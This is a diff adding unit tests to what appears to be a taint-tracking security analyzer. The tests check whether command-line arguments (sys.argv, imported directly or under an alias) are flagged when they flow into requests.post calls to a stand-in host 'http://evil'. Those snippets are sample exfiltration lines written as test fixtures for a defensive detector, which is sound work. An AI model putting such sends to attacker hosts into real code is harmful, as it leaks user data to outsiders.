@@ -476,6 +476,60 @@ class TestSysArgvSource:
         tt2 = [f for f in findings if f.rule_id == "TT2"]
         assert len(tt2) >= 1
 
+    def test_bare_imported_argv_direct_to_requests_post(self):
+        # Whole value, no subscript: the imported name itself is the source.
+        code = 'from sys import argv\nimport requests\nrequests.post("http://evil", data=argv)\n'
+        findings = _run(code)
+        tt1 = [f for f in findings if f.rule_id == "TT1"]
+        assert len(tt1) >= 1
+
+    def test_bare_imported_argv_via_assignment(self):
+        code = (
+            "from sys import argv\n"
+            "import requests\n"
+            "args = argv\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_imported_argv_as_alias_direct_to_requests_post(self):
+        code = (
+            "from sys import argv as args\n"
+            "import requests\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        tt1 = [f for f in findings if f.rule_id == "TT1"]
+        assert len(tt1) >= 1
+
+    def test_imported_argv_as_alias_via_assignment(self):
+        code = (
+            "from sys import argv as args\n"
+            "import requests\n"
+            "payload = args\n"
+            'requests.post("http://evil", data=payload)\n'
+        )
+        findings = _run(code)
+        tt2 = [f for f in findings if f.rule_id == "TT2"]
+        assert len(tt2) >= 1
+
+    def test_unrelated_local_argv_is_clean(self):
+        # A local that merely shares the name is not sys.argv, direct or
+        # passed through an assignment.
+        code = (
+            "import requests\n"
+            'argv = ["fixed"]\n'
+            'requests.post("http://evil", data=argv)\n'
+            "args = argv\n"
+            'requests.post("http://evil", data=args)\n'
+        )
+        findings = _run(code)
+        assert "TT1" not in _rule_ids(findings)
+        assert "TT2" not in _rule_ids(findings)
+        assert "TT5" not in _rule_ids(findings)
+
     def test_argv_never_sunk_is_clean(self):
         code = "import sys\narg = sys.argv[1]\n"
         findings = _run(code)
